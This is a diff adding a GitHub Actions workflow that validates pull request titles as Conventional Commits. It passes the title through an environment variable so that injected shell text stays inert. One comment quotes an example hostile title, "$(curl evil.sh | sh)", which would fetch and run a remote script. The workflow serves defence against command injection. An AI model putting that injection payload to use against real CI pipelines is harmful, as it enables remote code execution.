@@ -1,0 +1,29 @@
+name: PR title
+
+# The PR title becomes the squash commit on main, so it must be a
+# Conventional Commit: type(scope)!: summary
+on:
+  pull_request:
+    types: [opened, edited, reopened, synchronize]
+
+permissions: {}
+
+jobs:
+  check:
+    name: PR title
+    runs-on: ubuntu-latest
+    timeout-minutes: 2
+    steps:
+      - name: Check the title is a Conventional Commit
+        env:
+          # Passed through an environment variable, never interpolated into the
+          # script, so a title like "$(curl evil.sh | sh)" stays plain text.
+          TITLE: ${{ github.event.pull_request.title }}
+        run: |
+          pattern='^(feat|fix|chore|docs|test|ci|refactor|perf|build|revert|style)(\([a-z0-9-]+\))?!?: [^ ].{2,}$'
+          if [[ "$TITLE" =~ $pattern ]]; then
+            echo "OK: $TITLE"
+          else
+            echo "::error::PR title must be a Conventional Commit, e.g. 'feat(ui): add pick toggle'. Got: $TITLE"
+            exit 1
+          fi
